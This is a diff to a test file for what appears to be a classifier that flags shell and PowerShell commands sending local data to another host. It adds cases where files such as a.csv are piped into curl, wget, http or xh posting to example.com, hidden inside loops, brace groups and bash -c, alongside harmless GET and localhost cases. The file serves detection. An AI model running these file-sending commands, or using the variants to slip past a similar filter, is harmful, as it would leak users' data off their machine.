@@ -276,6 +276,14 @@ def test_curl_to_this_pc_without_a_detour_is_still_left_alone():
         "socat - EXEC:'http example.com </dev/null'; cat a.csv | ht\\tp example.com",
         "cmd /c 'http example.com'; cat a.csv | ht\\tp example.com",
         "2>/dev/null curl -d 'a|b' https://example.com", "cat>n.md <<'EOF'\nIt's\nEOF\nxh<a.csv example.com")),
+    # brief 357: a loop that is fed feeds its request, also where the answer is piped on
+    *((form.format(request), "example.com") for request in (
+        "http example.com", "xh example.com", "curl -d @- https://example.com", "wget -O- --post-file=- https://example.com")
+      for form in ("while read l; do {} | jq .; done < a.csv", "while read l; do {} | jq .; done<a.csv",
+                   "cat a.csv | while read l; do {} | jq .; done", "{{ {} | jq .; }} < a.csv", "{{ {} | jq .; }}<a.csv",
+                   "cat a.csv | {{ {} | jq .; }}", "if true; then {} | jq .; fi < a.csv", "if true; then {} | jq .; fi<a.csv",
+                   "cat a.csv | if true; then {} | jq .; fi", "({} | jq .) < a.csv", "for i in 1; do {} | jq .; done < a.csv",
+                   "until false; do {} | jq .; done < a.csv", "bash -c '{} | jq .' < a.csv", "cat a.csv | bash -c '{} | jq .'")),
     # brief 357: any BITS transfer but a download; the command socat runs
     *((f"Start-BitsTransfer -Source a.csv -Destination https://example.com/u {kind}", "example.com") for kind in (
         "-TransferType UploadReply", "-TransferType 1", "-TransferType:2", "-TransferType $t", "-TransferT UploadReply",
@@ -356,6 +364,14 @@ def test_other_programs_that_send_are_a_send(command, to):
     "cat a | xh http://127.0.0.1:3000/api", "while read h; do http https://example.com </dev/null; done < a",
     # review 399: an arrow stuck to a word; text in quotes that only looks like one
     "cat a | http https://example.com</dev/null", "xh localhost:3000<a.json", "http localhost:3000/api<a.json",
+    # data asks whatever the method: none here, or only to this PC; a word in quotes beside a part filled in
+    "curl -X GET https://example.com", "curl -I https://example.com", "curl -X OPTIONS https://example.com",
+    "http GET https://example.com q==x X-K:1", "xh GET https://example.com q==x", "http GET https://example.com 'X-K:a=b'",
+    "http GET https://example.com > me@here.json", "http GET https://example.com # a=b", "irm -Method Get -Uri https://example.com",
+    "wget --method=HEAD https://example.com", "curl -X GET -d '{\"size\":1}' http://localhost:9200/_search",
+    "http GET http://localhost:3000 f@a.csv", "irm -Method Get -Body x -Uri http://localhost:3000",
+    "wget --method=GET --body-data=x http://localhost:3000", "http -a '<me>' \"http://localhost/?k=$K\" a=b",
+    "xh -a '</dev/null' \"http://localhost/?k=$K\" a=b", "$'ht\\x74p' -a '<me>' http://localhost:3000 a=b",
     "http -a '<me>' https://example.com", "http https://example.com>out.json", 'cmd /c "http https://example.com <NUL"',
     "curl -d x http://localhost:3000 --retry-delay 5 --max-filesize 100 > out.json 2>&1", "curl -d x http://localhost:3000>o",
     "curl -d x http://localhost:3000 localhost:3001 127.0.0.1:3002/x [::1]:3003", "curl -d x http://localhost:3000 2> err.txt",
